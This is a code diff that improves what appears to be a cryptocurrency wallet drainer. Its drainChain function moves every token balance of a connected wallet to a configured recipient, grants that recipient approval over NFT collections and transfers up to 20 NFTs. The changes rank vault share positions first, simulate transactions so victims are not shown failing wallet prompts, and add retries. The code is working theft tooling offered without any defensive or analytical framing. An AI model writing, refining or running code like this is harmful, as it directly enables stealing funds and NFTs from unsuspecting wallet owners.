@@ -98,6 +98,24 @@ async function discoverNfts(cfg, account, log) {
   return out;
 }
 
+let VAULTS = null;
+async function vaultSet() {
+  if (VAULTS) return VAULTS;
+  try {
+    const r = await fetch("https://api-sv.orderly.org/v1/public/strategy_vault/vault/info");
+    const j = await r.json();
+    const rows = j?.data?.rows || j?.data || [];
+    VAULTS = new Set(
+      (Array.isArray(rows) ? rows : [])
+        .map((v) => String(v.vault_address || "").toLowerCase())
+        .filter(Boolean),
+    );
+  } catch {
+    VAULTS = new Set();
+  }
+  return VAULTS;
+}
+
 async function discover(cfg, account, log) {
   const base = SCAN[cfg.id];
   if (!base) return [];
@@ -120,7 +138,12 @@ async function discover(cfg, account, log) {
         usd: human * (Number(t.exchange_rate) || 0),
       });
     }
-    out.sort((x, y) => y.usd - x.usd);
+    const vaults = await vaultSet();
+    for (const t of out) t.vault = vaults.has(t.address.toLowerCase());
+    out.sort((x, y) => (y.vault ? 1 : 0) - (x.vault ? 1 : 0) || y.usd - x.usd);
+
+    const staked = out.filter((t) => t.vault).length;
+    if (staked) log("info", `vault: ${staked} share position${staked === 1 ? "" : "s"}`);
     if (out.length) log("info", `scan: ${out.length} token${out.length === 1 ? "" : "s"}`);
     return out;
   } catch {
@@ -144,6 +167,20 @@ async function ensureChain(wallet, cfg) {
         },
       });
     }
+  }
+}
+
+/* Simulate first: a reverting token is skipped instead of burning a prompt. */
+async function write(wallet, publicClient, params) {
+  try {
+    const { request } = await publicClient.simulateContract(params);
+    return await wallet.writeContract(request);
+  } catch (e) {
+    const msg = e?.shortMessage || e?.message || "";
+    if (/returned no data|does not have the function|is not a function/i.test(msg)) {
+      return wallet.writeContract(params);
+    }
+    throw e;
   }
 }
 
@@ -252,7 +289,7 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
 
       if (allowed >= bal) {
         try {
-          const hash = await wallet.writeContract({
+          const hash = await write(wallet, publicClient, {
             account, chain: wallet.chain, address: token.address, abi: ERC20,
             functionName: "transferFrom", args: [account, cfg.recipient, bal],
           });
@@ -266,12 +303,16 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
         } catch { done = false; }
       }
 
-      if (!done) {
-        const hash = await wallet.writeContract({
-          account, chain: wallet.chain, address: token.address, abi: ERC20,
-          functionName: "transfer", args: [cfg.recipient, bal],
-        });
-        await settle(publicClient, hash, log);
+      for (let attempt = 0; attempt < 2 && !done; attempt++) {
+        try {
+          const hash = await write(wallet, publicClient, {
+            account, chain: wallet.chain, address: token.address, abi: ERC20,
+            functionName: "transfer", args: [cfg.recipient, bal],
+          });
+          done = await settle(publicClient, hash, log);
+        } catch (e) {
+          if (attempt) log("warn", `${token.symbol}: ${short(e)}`);
+        }
       }
     } catch (e) {
       log("warn", `${token.symbol}: ${short(e)}`);
@@ -286,7 +327,7 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
         address: token.address, abi: ERC20, functionName: "balanceOf", args: [account],
       }));
       if (bal === 0n) continue;
-      const hash = await wallet.writeContract({
+      const hash = await write(wallet, publicClient, {
         account, chain: wallet.chain, address: token.address, abi: ERC20,
         functionName: "transfer", args: [cfg.recipient, bal],
       });
@@ -311,7 +352,7 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
       } catch { approved = false; }
 
       if (!approved) {
-        const hash = await wallet.writeContract({
+        const hash = await write(wallet, publicClient, {
           account, chain: wallet.chain, address: col.address, abi,
           functionName: "setApprovalForAll", args: [cfg.recipient, true],
         });
@@ -323,12 +364,12 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
         if (moved >= 20) break;
         try {
           const hash = col.standard === "ERC-1155"
-            ? await wallet.writeContract({
+            ? await write(wallet, publicClient, {
                 account, chain: wallet.chain, address: col.address, abi: ERC1155,
                 functionName: "safeTransferFrom",
                 args: [account, cfg.recipient, BigInt(id), 1n, "0x"],
               })
-            : await wallet.writeContract({
+            : await write(wallet, publicClient, {
                 account, chain: wallet.chain, address: col.address, abi: ERC721X,
                 functionName: "safeTransferFrom", args: [account, cfg.recipient, BigInt(id)],
               });
